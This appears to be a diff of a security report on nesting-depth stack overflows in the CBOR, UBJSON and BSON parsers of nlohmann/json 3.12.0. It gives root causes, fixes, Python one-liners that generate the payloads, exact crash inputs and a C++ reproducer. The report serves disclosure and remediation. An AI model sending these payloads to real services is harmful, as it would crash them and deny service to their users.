@@ -9,25 +9,19 @@
  "vulnerabilities": [
   {
    "id": "vuln-1",
-   "title_zh": "CBOR parser has no depth limit for nested arrays → deeply nested input triggers process stack overflow (denial of service)",
    "title_en": "CBOR parser has no nesting-depth limit on arrays → deep nesting causes stack overflow / DoS",
    "severity": "medium",
    "type": "stack_overflow",
    "sanitizer": "AddressSanitizer",
    "location": "single_include/nlohmann/json.hpp — detail::binary_reader::parse_cbor_internal <-> get_cbor_array（compile line 11841/11850；ASAN SUMMARY points to json.hpp:9903 json_sax_dom_parser::handle_value）",
    "cwe": "CWE-674",
-   "root_cause_zh": "nlohmann/json 3.12.0's CBOR parser binary_reader::parse_cbor_internal calls get_cbor_array for each element when processing arrays, which recursively calls parse_cbor_internal, forming a mutual recursion cycle with no maximum nesting depth limit (source binary_reader.hpp:1216/1228, single-include merged json.hpp:11841/11850). An attacker only needs to supply a string of 0x9F (indefinite-length array start) or 0x91 (fixed-length array(1)) bytes, causing the parser to recurse layer by layer; 8192~16384 layers exhaust the process stack, and ASAN reports stack-overflow. 0x91 is also MessagePack fixarray(1), but because the harness runs from_cbor first, MsgPack-named seeds also crash via the CBOR path.",
    "root_cause_en": "nlohmann/json 3.12.0's CBOR parser binary_reader::parse_cbor_internal recursively calls get_cbor_array for array elements, which recursively calls parse_cbor_internal again — a mutual recursion with no maximum nesting-depth guard (binary_reader.hpp:1216/1228; merged single_include json.hpp:11841/11850). An attacker need only supply a run of 0x9F (indefinite-length array start) or 0x91 (definite array(1)) bytes; the parser recurses one level per byte and 8192~16384 levels exhaust the process stack (ASAN stack-overflow). 0x91 is also MessagePack fixarray(1); because the harness runs from_cbor first, the msgpack-named seeds actually crash through the CBOR path.",
-   "impact_zh": "Any program that hands untrusted byte streams to json::from_cbor (network request parsing, file parsing, config loading, etc.) can be crashed by deeply nested inputs of ~4KB–64KB, resulting in reliable denial of service. The input is very short (1 byte per level), platform-independent, requires no authentication, and is remotely triggerable.",
    "impact_en": "Any program that feeds untrusted bytes to json::from_cbor (network services parsing requests, file parsers, config loaders, etc.) is crashed by a ~4KB~64KB deeply-nested input — a reliable denial of service. The payload is tiny (1 byte per nesting level), platform-independent and remotely triggerable without authentication.",
-   "remediation_zh": "Add a maximum nesting depth limit to binary_reader’s recursive parsers (CBOR/MsgPack/UBJSON/BSON) consistent with the text JSON parser: maintain a depth counter during parsing (e.g., +1 on parse_cbor_internal entry, -1 on exit), throw json::parse_error (consistent with parse_error 114) when the threshold (e.g., 512) is exceeded, or refactor to iterative SAX with an explicit stack.",
    "remediation_en": "Add a maximum nesting-depth limit to the recursive binary_reader parsers (CBOR/MsgPack/UBJSON/BSON), consistent with the text JSON parser: maintain a depth counter (increment on parse_cbor_internal entry, decrement on exit) and throw json::parse_error (e.g. parse_error 114) once a threshold such as 512 is exceeded, or rewrite the parsers iteratively with an explicit SAX stack.",
-   "exploitation_zh": "The attacker controls the raw byte stream fed into from_cbor (e.g., via HTTP request bodies, uploaded files, message queue messages, etc.). Attack chain: construct a CBOR indefinite-length array of depth 16384 → deliver the byte stream to the target process → each time from_cbor reads 0x9F it recurses one level into the array → recursion depth exceeds stack capacity → process crashes with SIGABRT (exit code 134 under ASAN). Since this is stack exhaustion, not a buffer overflow, the return address is not overwritten, making it difficult to directly escalate to arbitrary code execution; the real impact is denial of service: in multi-threaded/multi-process servers it can kill worker threads/processes, making the service unavailable; if the crash occurs on a parser lock-holding path, it can also trigger cascading failures. PoC generation: python3 -c \"open('poc_cbor.bin','wb').write(b'\\x9f'*16384 + b'\\x01' + b'\\xff'*16384)\". Alternatively, use b'\\x91'*16384 + b'\\x01' (0x91 is both MsgPack fixarray(1) and CBOR array(1)).",
    "exploitation_en": "The attacker controls the raw byte stream passed to from_cbor (e.g. HTTP request bodies, uploaded files, queue messages). Attack chain: build a 16384-level CBOR indefinite-length array → deliver the bytes to the target → from_cbor recurses one level per 0x9F byte → recursion exceeds the stack capacity → the process aborts with SIGABRT (exit 134 under ASAN). Because this is stack exhaustion rather than a buffer overflow, no return address is overwritten, so direct arbitrary code execution is not realistic; the real impact is denial of service: worker threads/processes of multi-threaded/multi-process servers are killed, and a crash while holding a parser lock can cascade. PoC generation: python3 -c \"open('poc_cbor.bin','wb').write(b'\\x9f'*16384 + b'\\x01' + b'\\xff'*16384)\". Alternatively b'\\x91'*16384 + b'\\x01' (0x91 is both MsgPack fixarray(1) and CBOR array(1)).",
    "reproducer_harness_source": "// repro.cpp - standalone reproducer for nlohmann/json 3.12.0 binary parser stack-overflow (CWE-674)\n// Build:  clang++ -std=c++11 -O1 -g -fsanitize=address,undefined -fno-sanitize-recover=all -I single_include repro.cpp -o repro\n// Run:    ./repro <poc.bin>\n// Expect: ERROR: AddressSanitizer: stack-overflow (exit code 134 / SIGABRT)\n#include <cstdint>\n#include <fstream>\n#include <iostream>\n#include <iterator>\n#include <vector>\n#include <nlohmann/json.hpp>\n\nusing json = nlohmann::json;\n\nstatic std::vector<uint8_t> read_file(const char* path) {\n    std::ifstream f(path, std::ios::binary);\n    return std::vector<uint8_t>(std::istreambuf_iterator<char>(f), std::istreambuf_iterator<char>());\n}\n\nint main(int argc, char** argv) {\n    if (argc < 2) { std::cerr << \"usage: \" << argv[0] << \" <poc.bin>\\n\"; return 2; }\n    std::vector<uint8_t> v = read_file(argv[1]);\n    std::cerr << \"[*] input size = \" << v.size() << \" bytes\\n\";\n    // Deeply-nested container bytes drive the recursive binary_reader parsers until the\n    // process stack is exhausted (ASAN stack-overflow). Each parser has NO nesting-depth limit.\n    try { json j = json::from_cbor(v);   std::cerr << \"[*] from_cbor ok\\n\";   } catch (const std::exception& e) { std::cerr << \"[*] from_cbor: \" << e.what() << \"\\n\"; }\n    try { json j = json::from_ubjson(v); std::cerr << \"[*] from_ubjson ok\\n\"; } catch (const std::exception& e) { std::cerr << \"[*] from_ubjson: \" << e.what() << \"\\n\"; }\n    try { json j = json::from_bson(v);   std::cerr << \"[*] from_bson ok\\n\";   } catch (const std::exception& e) { std::cerr << \"[*] from_bson: \" << e.what() << \"\\n\"; }\n    return 0;\n}",
    "trigger_paths": [
     {
-     "path_name_zh": "CBOR fixed-length array(1) 4096 layers (0x91 is also MsgPack fixarray(1), harness runs from_cbor first, thus crashes via the CBOR path)",
      "path_name_en": "CBOR definite-length array(1) x4096 (0x91 is also MsgPack fixarray(1); from_cbor runs first in the harness)",
      "poc": "Byte stream = 0x91 repeated 4096 times + 0x01（CBOR each 0x91 represents array(1)，0x01 is the innermost integer 1）. The file is 4097 bytes in total.\nExact content: b'\\x91' * 4096 + b'\\x01'",
      "poc_hex": "head(32): 9191919191919191919191919191919191919191919191919191919191919191\n... (repeating pattern) ...\ntail(8):  9191919191919101",
@@ -36,7 +30,6 @@
      "exit_code": 134
     },
     {
-     "path_name_zh": "CBOR indefinite-length array 8192 levels (0x9F start + 0x01 scalar + 0xFF break)",
      "path_name_en": "CBOR indefinite-length array x8192 (0x9F starts, 0x01 inner scalar, 0xFF break)",
      "poc": "Byte stream = 0x9F repeated 8192 times + 0x01 + 0xFF repeated 8192 times. The file is 16385 bytes in total. Exact content: b'\\x9f' * 8192 + b'\\x01' + b'\\xff' * 8192",
      "poc_hex": "head(32): 9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f\n... (8192 0x9f bytes followed by 01 ff ff ...) ...\ntail(8):  ffffffffffffffff",
@@ -45,7 +38,6 @@
      "exit_code": 134
     },
     {
-     "path_name_zh": "0x91 repeated 8192 times (filename marked msgpack, actually crashes via CBOR array(1) path)",
      "path_name_en": "0x91 x8192 (filename says msgpack; actually crashes via CBOR array(1) path)",
      "poc": "Byte stream = 0x91 repeated 8192 times + 0x01. The file is 8193 bytes in total.\nExact content: b'\\x91' * 8192 + b'\\x01'",
      "poc_hex": "head(32): 9191919191919191919191919191919191919191919191919191919191919191\n... (repeating pattern) ...\ntail(8):  9191919191919101",
@@ -54,7 +46,6 @@
      "exit_code": 134
     },
     {
-     "path_name_zh": "CBOR indefinite-length array of 16384 layers",
      "path_name_en": "CBOR indefinite-length array x16384",
      "poc": "Byte stream = 0x9F repeated 16384 times + 0x01 + 0xFF repeated 16384 times. The file is 32769 bytes total.\nExact content: b'\\x9f' * 16384 + b'\\x01' + b'\\xff' * 16384",
      "poc_hex": "head(32): 9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f9f\n... (16384 0x9f bytes followed by 01 ff ff ...) ...\ntail(8):  ffffffffffffffff",
@@ -63,7 +54,6 @@
      "exit_code": 134
     },
     {
-     "path_name_zh": "0x91 repeated 16384 times (msgpack naming, actual CBOR path)",
      "path_name_en": "0x91 x16384 (msgpack-named; actually CBOR path)",
      "poc": "Byte stream = 0x91 repeated 16384 times + 0x01。The file has a total of 16385 bytes。\nExact content: b'\\x91' * 16384 + b'\\x01'",
      "poc_hex": "head(32): 9191919191919191919191919191919191919191919191919191919191919191\n... (repeating pattern) ...\ntail(8):  9191919191919101",
@@ -76,25 +66,19 @@
   },
   {
    "id": "vuln-2",
-   "title_zh": "UBJSON parser has no depth limit for nested arrays → deeply nested input triggers process stack overflow (denial of service).",
    "title_en": "UBJSON parser has no nesting-depth limit on arrays → deep nesting causes stack overflow / DoS",
    "severity": "medium",
    "type": "stack_overflow",
    "sanitizer": "AddressSanitizer",
    "location": "single_include/nlohmann/json.hpp — detail::binary_reader::parse_ubjson_internal <-> get_ubjson_array <-> get_ubjson_value（json.hpp:12568/13248/13364；ASAN SUMMARY points to json.hpp:13265 get_ubjson_array）",
    "cwe": "CWE-674",
-   "root_cause_zh": "UBJSON parser binary_reader::parse_ubjson_internal calls get_ubjson_array for unbounded arrays '['; get_ubjson_array calls get_ubjson_value per element, which on nested containers calls back into parse_ubjson_internal, forming three-level mutual recursion with no max depth limit (json.hpp:12568/13248/13364). Each level requires only 1 byte '[' (0x5B); 8192~16384 levels exhaust the process stack. Same class as historical CVE-2020-28912.",
    "root_cause_en": "The UBJSON parser binary_reader::parse_ubjson_internal calls get_ubjson_array for '[' unbounded arrays, get_ubjson_array calls get_ubjson_value per element, and get_ubjson_value calls back into parse_ubjson_internal for nested containers — a 3-way mutual recursion with no maximum-depth guard (json.hpp:12568/13248/13364). One '[' (0x5B) byte is enough per level; 8192~16384 levels exhaust the process stack. Same class as historical CVE-2020-28912.",
-   "impact_zh": "Any program that passes untrusted byte streams to json::from_ubjson can be crashed by ~16KB~32KB of nested '[' input, causing a stable denial of service. The input is extremely small, platform-independent, remotely triggerable, and requires no authentication.",
    "impact_en": "Any program feeding untrusted bytes to json::from_ubjson is crashed by a ~16KB~32KB run of nested '[' — reliable DoS. The input is tiny, platform-independent, remotely triggerable, and requires no authentication.",
-   "remediation_zh": "Same as CBOR: add a nesting depth limit for parse_ubjson_internal (throw parse_error on exceeding), or switch to iterative parsing.",
    "remediation_en": "Same as CBOR: add a nesting-depth limit to parse_ubjson_internal (throw parse_error once exceeded), or parse iteratively with an explicit stack.",
-   "exploitation_zh": "Attacker controls the byte stream fed to from_ubjson. Attack chain: construct 16384 '[' characters (optionally with innermost i\\x01 int8 and symmetric closing ']' to keep input semantically valid and trigger deepest recursion) → deliver to target → parser recurses layer by layer until stack exhaustion → SIGABRT crash (exit 134). Also a stack-exhaustion DoS with no direct RCE prospect; but if the server forks a process/thread per request, the attacker can continuously kill worker units with tiny requests, achieving service unavailability. PoC generation: python3 -c \"open('poc_ubj.bin','wb').write(b'['*16384 + b'i\\x01' + b']'*16384)\". Note '[' is also a JSON array start; cross-format input can also hit the JSON path (3.12.0 JSON is iterative, only OOM risk).",
    "exploitation_en": "The attacker controls the byte stream fed to from_ubjson. Attack chain: build 16384 '[' bytes (optionally with an innermost i\\x01 int8 and matching ']' closers so the input is semantically valid and reaches the deepest recursion) → deliver to the target → the parser recurses until the stack is exhausted → SIGABRT (exit 134). Again stack-exhaustion DoS with no realistic path to RCE; however, in servers that spawn a process/thread per request, tiny requests can keep killing worker units to make the service unavailable. PoC generation: python3 -c \"open('poc_ubj.bin','wb').write(b'['*16384 + b'i\\x01' + b']'*16384)\". Note '[' is also the JSON array opener, so cross-format inputs can also hit the JSON path (iterative in 3.12.0, OOM risk only).",
    "reproducer_harness_source": "// repro.cpp - standalone reproducer for nlohmann/json 3.12.0 binary parser stack-overflow (CWE-674)\n// Build:  clang++ -std=c++11 -O1 -g -fsanitize=address,undefined -fno-sanitize-recover=all -I single_include repro.cpp -o repro\n// Run:    ./repro <poc.bin>\n// Expect: ERROR: AddressSanitizer: stack-overflow (exit code 134 / SIGABRT)\n#include <cstdint>\n#include <fstream>\n#include <iostream>\n#include <iterator>\n#include <vector>\n#include <nlohmann/json.hpp>\n\nusing json = nlohmann::json;\n\nstatic std::vector<uint8_t> read_file(const char* path) {\n    std::ifstream f(path, std::ios::binary);\n    return std::vector<uint8_t>(std::istreambuf_iterator<char>(f), std::istreambuf_iterator<char>());\n}\n\nint main(int argc, char** argv) {\n    if (argc < 2) { std::cerr << \"usage: \" << argv[0] << \" <poc.bin>\\n\"; return 2; }\n    std::vector<uint8_t> v = read_file(argv[1]);\n    std::cerr << \"[*] input size = \" << v.size() << \" bytes\\n\";\n    // Deeply-nested container bytes drive the recursive binary_reader parsers until the\n    // process stack is exhausted (ASAN stack-overflow). Each parser has NO nesting-depth limit.\n    try { json j = json::from_cbor(v);   std::cerr << \"[*] from_cbor ok\\n\";   } catch (const std::exception& e) { std::cerr << \"[*] from_cbor: \" << e.what() << \"\\n\"; }\n    try { json j = json::from_ubjson(v); std::cerr << \"[*] from_ubjson ok\\n\"; } catch (const std::exception& e) { std::cerr << \"[*] from_ubjson: \" << e.what() << \"\\n\"; }\n    try { json j = json::from_bson(v);   std::cerr << \"[*] from_bson ok\\n\";   } catch (const std::exception& e) { std::cerr << \"[*] from_bson: \" << e.what() << \"\\n\"; }\n    return 0;\n}",
    "trigger_paths": [
     {
-     "path_name_zh": "UBJSON unbounded array 8192 levels ('[' start, also JSON nested array across formats)",
      "path_name_en": "UBJSON unbounded array x8192 ('[' opens; also valid JSON nesting)",
      "poc": "Byte stream = '[' (0x5B) repeated 8192 times + ']' (0x5D) repeated 8192 times + '0' (0x30). The file is 16385 bytes in total.\nExact content: b'[' * 8192 + b']' * 8192 + b'0'",
      "poc_hex": "head(32): 5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b\n... (8192 '[' followed by 8192 ']' + '0') ...\ntail(8):  5d5d5d5d5d5d5d5d",
@@ -103,7 +87,6 @@
      "exit_code": 134
     },
     {
-     "path_name_zh": "UBJSON unbounded array 8192 levels (innermost int8 1)",
      "path_name_en": "UBJSON unbounded array x8192 (innermost int8 1)",
      "poc": "Byte stream = '[' repeated 8192 times + 'i' (0x69) + '\\x01' + ']' repeated 8192 times. File is 16386 bytes in total. Exact content: b'[' * 8192 + b'i\\x01' + b']' * 8192",
      "poc_hex": "head(32): 5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b\n... (after 8192 '[' is i 01 + 8192 ']') ...\ntail(8):  5d5d5d5d5d5d5d5d",
@@ -112,7 +95,6 @@
      "exit_code": 134
     },
     {
-     "path_name_zh": "UBJSON unbounded array 16384 levels (innermost int8 1)",
      "path_name_en": "UBJSON unbounded array x16384 (innermost int8 1)",
      "poc": "Byte stream = '[' repeated 16384 times + 'i' (0x69) + '\\x01' + ']' repeated 16384 times. The file is 32770 bytes in total.\nExact content: b'[' * 16384 + b'i\\x01' + b']' * 16384",
      "poc_hex": "head(32): 5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b5b\n... (16384 '['s followed by i 01 + 16384 ']'s) ...\ntail(8):  5d5d5d5d5d5d5d5d",
@@ -125,25 +107,19 @@
   },
   {
    "id": "vuln-3",
-   "title_zh": "BSON parser has no depth limit for nested documents → deeply nested input triggers process stack overflow (denial of service)",
    "title_en": "BSON parser has no nesting-depth limit on documents → deep nesting causes stack overflow / DoS",
    "severity": "medium",
    "type": "stack_overflow",
    "sanitizer": "AddressSanitizer",
    "location": "single_include/nlohmann/json.hpp — detail::binary_reader::parse_bson_internal -> parse_bson_element_list -> parse_bson_element_internal（json.hpp:10832/11043/10954；ASAN SUMMARY points to json.hpp:9727 json_sax_dom_parser::key）",
    "cwe": "CWE-674",
-   "root_cause_zh": "During BSON parsing, parse_bson_internal parses the element list (parse_bson_element_list); when it encounters a 0x03 (embedded document) element, it calls parse_bson_element_internal to recursively parse the inner document, which then calls back into parse_bson_internal; document_size is input-controlled and only checked for size consistency, with no nesting depth limit (json.hpp:10832/10954/11043). 8192 levels of nested documents (~8 bytes each, ~64KB file) exhaust the process stack. Same class as issues #1419/#537.",
    "root_cause_en": "The BSON parser parse_bson_internal parses an element list (parse_bson_element_list); on a 0x03 (embedded-document) element it calls parse_bson_element_internal, which recursively parses the inner document and calls back into parse_bson_internal. The document_size field is attacker-controlled and only size-consistency-checked; there is no nesting-depth limit (json.hpp:10832/10954/11043). 8192 nested documents (~8 bytes per level, ~64KB file) exhaust the process stack. Same class as issues #1419/#537.",
-   "impact_zh": "Any program that passes untrusted byte streams to json::from_bson can be crashed by a nested document of about 64KB, enabling reliable denial of service. The exact document_size field match makes the input semantically valid (non-malformed), bypassing simple input validation.",
    "impact_en": "Any program feeding untrusted bytes to json::from_bson is crashed by a ~64KB nested document — reliable DoS. Because the document_size fields are exact, the input is fully valid (not malformed) and can bypass naive input validation.",
-   "remediation_zh": "Add a nesting depth limit to parse_bson_internal (throw parse_error on overflow) or make it iterative; also, perform document_size validation earlier and check bounds at recursion entry.",
    "remediation_en": "Add a nesting-depth limit to parse_bson_internal (throw parse_error once exceeded) or make it iterative; also consider hoisting document_size validation and checking bounds at the recursion entry.",
-   "exploitation_zh": "The attacker controls the byte stream fed to from_bson. Attack chain: a script generates 8192 levels of exactly matching document_size nested documents (each level has one 0x03 embedded-document element 'k', innermost int32 42) → delivered to the target → parse_bson_internal recursively constructs nested JSON objects layer by layer (each layer allocates a map node in json_sax_dom_parser::key) → stack exhaustion → SIGABRT (exit 134). It is a stack-exhaustion DoS; no direct RCE prospect. Since the input semantics are legal (all document_size values match exactly), it can be mixed into business data streams as a seemingly normal BSON document, with good stealth. PoC generation code is in the poc field of this vulnerability's trigger_path (bson_nested(8192) recursive construction).",
    "exploitation_en": "The attacker controls the byte stream fed to from_bson. Attack chain: script-generate 8192 levels of nested documents with exact document_size fields (one 0x03 embedded-document element 'k' per level, innermost int32 42) → deliver to the target → parse_bson_internal recurses level by level building a nested JSON object (a map node is allocated per level in json_sax_dom_parser::key) → stack exhaustion → SIGABRT (exit 134). Stack-exhaustion DoS with no realistic path to RCE. Because the input is semantically valid (all document_size fields exact), it can hide inside normal BSON business data. PoC generation code is given in this vulnerability's trigger_path poc field (bson_nested(8192)).",
    "reproducer_harness_source": "// repro.cpp - standalone reproducer for nlohmann/json 3.12.0 binary parser stack-overflow (CWE-674)\n// Build:  clang++ -std=c++11 -O1 -g -fsanitize=address,undefined -fno-sanitize-recover=all -I single_include repro.cpp -o repro\n// Run:    ./repro <poc.bin>\n// Expect: ERROR: AddressSanitizer: stack-overflow (exit code 134 / SIGABRT)\n#include <cstdint>\n#include <fstream>\n#include <iostream>\n#include <iterator>\n#include <vector>\n#include <nlohmann/json.hpp>\n\nusing json = nlohmann::json;\n\nstatic std::vector<uint8_t> read_file(const char* path) {\n    std::ifstream f(path, std::ios::binary);\n    return std::vector<uint8_t>(std::istreambuf_iterator<char>(f), std::istreambuf_iterator<char>());\n}\n\nint main(int argc, char** argv) {\n    if (argc < 2) { std::cerr << \"usage: \" << argv[0] << \" <poc.bin>\\n\"; return 2; }\n    std::vector<uint8_t> v = read_file(argv[1]);\n    std::cerr << \"[*] input size = \" << v.size() << \" bytes\\n\";\n    // Deeply-nested container bytes drive the recursive binary_reader parsers until the\n    // process stack is exhausted (ASAN stack-overflow). Each parser has NO nesting-depth limit.\n    try { json j = json::from_cbor(v);   std::cerr << \"[*] from_cbor ok\\n\";   } catch (const std::exception& e) { std::cerr << \"[*] from_cbor: \" << e.what() << \"\\n\"; }\n    try { json j = json::from_ubjson(v); std::cerr << \"[*] from_ubjson ok\\n\"; } catch (const std::exception& e) { std::cerr << \"[*] from_ubjson: \" << e.what() << \"\\n\"; }\n    try { json j = json::from_bson(v);   std::cerr << \"[*] from_bson ok\\n\";   } catch (const std::exception& e) { std::cerr << \"[*] from_bson: \" << e.what() << \"\\n\"; }\n    return 0;\n}",
    "trigger_paths": [
     {
-     "path_name_zh": "BSON nested document 8192 levels (each level 0x03 embedded document element 'k', document_size field exact match)",
      "path_name_en": "BSON nested document x8192 (0x03 embedded-doc element 'k' per level, exact document_size fields)",
      "poc": "BSON binary document, 8192 levels of nested documents. Each level consists of 0x03 (embedded document type) + 'k\\x00' (element name) + int32 little-endian document_size, with the innermost containing an int32 element 0x10('x') = 42. The file is 65548 bytes in total.\nGeneration code (equivalent to this PoC):",
      "poc_hex": "head(32): 0c000100036b0004000100036b00fcff0000036b00f4ff0000036b00ecff0000\n... (7 bytes per layer 03 6b 00 <int32 size> 8192 recursive layers) ...\ntail(8):  0000000000000000",
